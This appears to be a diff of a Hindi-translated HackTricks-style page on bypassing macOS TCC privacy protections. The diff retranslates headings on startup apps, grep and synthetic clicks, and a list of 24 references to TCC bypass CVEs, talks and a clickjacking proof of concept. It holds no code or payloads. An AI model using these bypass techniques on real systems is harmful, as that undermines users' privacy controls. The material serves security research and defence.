+## <span class="translation-source-anchor" id="by-startup-apps"></span>स्टार्टअप ऐप्स के ज़रिए
 
 
 {{#ref}}
 ../../../../macos-auto-start-locations.md
 {{#endref}}
 
-## grep के जरिए
+## <span class="translation-source-anchor" id="by-grep"></span>grep के ज़रिए
 
-कई मौकों पर files emails, phone numbers, messages... जैसी संवेदनशील जानकारी ऐसी जगहों पर store करती हैं जो सुरक्षित नहीं हैं (Apple में इसे vulnerability माना जाता है)।
+कई मौकों पर फ़ाइलें ईमेल, फ़ोन नंबर, संदेश जैसी संवेदनशील जानकारी असुरक्षित स्थानों पर संग्रहित करती हैं (जिसे Apple में भेद्यता माना जाता है)।
 
 <figure><img src="../../../../../images/image (474).png" alt=""><figcaption></figcaption></figure>
 
-## Synthetic Clicks
+## <span class="translation-source-anchor" id="synthetic-clicks"></span>सिंथेटिक क्लिक
 
-अब यह काम नहीं करता, लेकिन [**पहले करता था**](https://twitter.com/noarfromspace/status/639125916233416704/photo/1)**:**
+यह अब काम नहीं करता, लेकिन [**पहले करता था**](https://twitter.com/noarfromspace/status/639125916233416704/photo/1)**:**
 
 <figure><img src="../../../../../images/image (29).png" alt=""><figcaption></figcaption></figure>
 
-[**CoreGraphics events**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf) का उपयोग करने का एक और तरीका:<sup>[[17]](#references)</sup>
+[**CoreGraphics इवेंट्स**](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf) का उपयोग करने का एक और तरीका:<sup>[[17]](#references)</sup>
 
 <figure><img src="../../../../../images/image (30).png" alt="" width="563"><figcaption></figcaption></figure>
 
@@ -558,28 +558,28 @@ Each entry client (bundle ID या executable path) से keyed होती �
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
-- [1] [CVE-2020–9934: macOS Transparency, Consent, and Control (TCC) Framework को bypass करना](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
-- [2] [संयोग और योजना से macOS TCC User Privacy Protections को bypass करना](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
-- [3] [CVE-2022-22655 - TCC Location Services bypass (मूल रिपोर्ट)](https://theevilbit.github.io/posts/cve-2022-22655/)
-- [4] [Carmen Sandiego दुनिया में कहाँ है: macOS पर Location Services का दुरुपयोग](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
-- [5] [Jamf Threat Labs - CVE-2024-44131: TCC bypass से iCloud का data चुराना](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
-- [6] [SQLite - `test_sqllog.c` (SQLITE_ENABLE_SQLLOG env variables)](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)
-- [7] [Apple - DYLD environment variables entitlement की अनुमति दें](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
-- [8] [The Eclectic Light Company - Notarization: hardened runtime](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
-- [9] [XCSSET malware में Zero-Day TCC bypass का पता चला](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
-- [10] [OBTS v5.0: "आपके Mac पर जो होता है, क्या वह Apple के iCloud तक ही रहता है?!" - Wojciech Regula](https://www.youtube.com/watch?v=_6e2LhmxVc0)
-- [11] [macOS की नई vulnerability, "powerdir," से unauthorized user data access हो सकता है](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/)
-- [12] [Home directory बदलें और TCC bypass करें, यानी CVE-2020-27937](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)
-- [13] [Music चलाएँ और TCC bypass करें, यानी CVE-2020-29621](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)
-- [14] [एक (Fire)fox को कैसे लूटें](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
-- [15] [CVE-2023-26818 - macOS में Telegram के जरिए TCC bypass करना](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
-- [16] [Kandji - Apple Vulnerabilities का पता लगाना: diskarbitrationd और storagekitd Audit Part 2](https://www.kandji.io/blog/macos-audit-story-part2)
-- [17] [Patrick Wardle - Objective by the Sea v2.0: Synthetic Clicks और CoreGraphics Event Taps](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
-- [18] [breakpointHQ/TCC-ClickJacking - Proof of Concept](https://github.com/breakpointHQ/TCC-ClickJacking)
-- [19] [Stack Overflow - OS X पर environment variables set करना](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686)
-- [20] [theevilbit - CVE-2020-9771: mount_apfs TCC bypass और privilege escalation](https://theevilbit.github.io/posts/cve_2020_9771/)
-- [21] [theevilbit - CVE-2021-30808: TCC database के ऊपर mount करके TCC bypass करना](https://theevilbit.github.io/posts/cve-2021-30808/)
-- [22] [macOS Privacy Mechanisms को bypass करने के 20+ तरीके](https://www.youtube.com/watch?v=W9GxnP8c8FU)
-- [23] [TCC के खिलाफ Knockout जीत - MacOS Privacy Mechanisms को bypass करने के 20+ नए तरीके](https://www.youtube.com/watch?v=a9hsxPdRxsY)
-- [24] [Spotlight से Apple Intelligence तक — macOS AI को चलाने वाला data चुराने के लिए 0day का दुरुपयोग](https://objective-see.org/blog/blog_0x81.html)
+- [1] [CVE-2020–9934: macOS Transparency, Consent, and Control (TCC) फ़्रेमवर्क को बाईपास करना](https://medium.com/@mattshockl/cve-2020-9934-bypassing-the-os-x-transparency-consent-and-control-tcc-framework-for-4e14806f1de8)
+- [2] [macOS TCC उपयोगकर्ता गोपनीयता सुरक्षा को संयोगवश और जान-बूझकर बाईपास करना](https://www.sentinelone.com/labs/bypassing-macos-tcc-user-privacy-protections-by-accident-and-design/)
+- [3] [CVE-2022-22655 - TCC लोकेशन सर्विसेज़ बाईपास (मूल रिपोर्ट)](https://theevilbit.github.io/posts/cve-2022-22655/)
+- [4] [कारमेन सैनडिएगो दुनिया में कहाँ है: macOS पर लोकेशन सर्विसेज़ का दुरुपयोग](https://slyd0g.medium.com/where-in-the-world-is-carmen-sandiego-abusing-location-services-on-macos-10e9f4eefb71)
+- [5] [Jamf Threat Labs - CVE-2024-44131: TCC बाईपास iCloud से डेटा चुराता है](https://www.jamf.com/blog/tcc-bypass-steals-data-from-icloud/)
+- [6] [SQLite - `test_sqllog.c` (SQLITE_ENABLE_SQLLOG पर्यावरण चर)](https://github.com/sqlite/sqlite/blob/master/src/test_sqllog.c)
+- [7] [Apple - DYLD एनवायरनमेंट वेरिएबल्स की अनुमति देने वाला एंटाइटलमेंट](https://developer.apple.com/documentation/bundleresources/entitlements/com.apple.security.cs.allow-dyld-environment-variables)
+- [8] [The Eclectic Light Company - नोटरीकरण: हार्डन्ड रनटाइम](https://eclecticlight.co/2021/01/07/notarization-the-hardened-runtime/)
+- [9] [XCSSET मैलवेयर में ज़ीरो-डे TCC बाईपास का पता चला](https://www.jamf.com/blog/zero-day-tcc-bypass-discovered-in-xcsset-malware/)
+- [10] [OBTS v5.0: "आपके Mac पर जो होता है, क्या वह Apple के iCloud पर रहता है?!" - Wojciech Regula](https://www.youtube.com/watch?v=_6e2LhmxVc0)
+- [11] [macOS की नई भेद्यता, "powerdir," से उपयोगकर्ता के डेटा तक अनधिकृत पहुँच मिल सकती है](https://www.microsoft.com/en-us/security/blog/2022/01/10/new-macos-vulnerability-powerdir-could-lead-to-unauthorized-user-data-access/)
+- [12] [होम डायरेक्टरी बदलना और TCC को बाईपास करना, उर्फ़ CVE-2020-27937](https://wojciechregula.blog/post/change-home-directory-and-bypass-tcc-aka-cve-2020-27937/)
+- [13] [संगीत चलाकर TCC को बाईपास करना, उर्फ़ CVE-2020-29621](https://wojciechregula.blog/post/play-the-music-and-bypass-tcc-aka-cve-2020-29621/)
+- [14] [फ़ायरफ़ॉक्स को कैसे लूटें](https://wojciechregula.blog/post/how-to-rob-a-firefox/)
+- [15] [CVE-2023-26818 - macOS में Telegram के ज़रिए TCC को बायपास करना](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
+- [16] [Kandji - Apple की कमज़ोरियों का पता लगाना: diskarbitrationd और storagekitd ऑडिट भाग 2](https://www.kandji.io/blog/macos-audit-story-part2)
+- [17] [Patrick Wardle - Objective by the Sea v2.0: सिंथेटिक क्लिक और CoreGraphics इवेंट टैप्स](https://objectivebythesea.org/v2/talks/OBTS_v2_Wardle.pdf)
+- [18] [breakpointHQ/TCC-ClickJacking - अवधारणा का प्रमाण](https://github.com/breakpointHQ/TCC-ClickJacking)
+- [19] [Stack Overflow - OS X पर पर्यावरण चर सेट करना](https://stackoverflow.com/questions/135688/setting-environment-variables-on-os-x/3756686#3756686)
+- [20] [theevilbit - CVE-2020-9771: mount_apfs से TCC को बायपास करना और विशेषाधिकार बढ़ाना](https://theevilbit.github.io/posts/cve_2020_9771/)
+- [21] [theevilbit - CVE-2021-30808: TCC डेटाबेस पर माउंट करके TCC को बायपास करना](https://theevilbit.github.io/posts/cve-2021-30808/)
+- [22] [macOS के गोपनीयता तंत्रों को बायपास करने के 20+ तरीके](https://www.youtube.com/watch?v=W9GxnP8c8FU)
+- [23] [TCC के विरुद्ध शानदार जीत - आपके macOS गोपनीयता तंत्रों को बायपास करने के 20+ नए तरीके](https://www.youtube.com/watch?v=a9hsxPdRxsY)
+- [24] [Spotlight से Apple Intelligence तक — macOS AI को ऊर्जा देने वाला डेटा चुराने के लिए 0day का दुरुपयोग](https://objective-see.org/blog/blog_0x81.html)
 {{#include ../../../../../banners/hacktricks-training.md}}
